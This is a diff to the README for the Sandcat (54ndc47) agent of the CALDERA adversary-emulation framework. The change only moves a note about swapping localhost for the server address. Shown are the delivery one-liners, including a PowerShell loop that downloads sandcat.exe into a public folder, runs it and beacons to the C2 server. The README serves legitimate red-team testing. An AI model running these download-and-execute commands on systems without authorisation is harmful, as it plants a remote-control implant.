@@ -2,6 +2,8 @@ The Sandcat plugin, otherwise known as 54ndc47, is the default agent that CALDER
 
 54ndc47 agents require network connectivity to CALDERA at port 8888.
 
+> The IP address will need to be updated from localhost to the IP/FQDN where CALDERA is hosted.
+
 ## Deploy 
 
 To deploy 54ndc47, use one of the built-in delivery commands which allows you to run the agent on any operating system. Each of these commands downloads the compiled 54ndc47 executable from CALDERA and runs it immediately:
@@ -20,7 +22,5 @@ while true; do curl -sk -X POST -H 'file:sandcat-linux' http://localhost:8888/fi
 ```
 while($true) {$url="http://localhost:8888/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("file","sandcat.exe");$output="C:\Users\Public\sandcat.exe";$wc.DownloadFile($url,$output);C:\Users\Public\sandcat.exe http://localhost:8888 my_group; sleep 60}
 ```
-
-> The IP address will need to be updated from localhost to the IP/FQDN where CALDERA is hosted.
 
 Once the agent is running, it should show log messages when it beacons into CALDERA.
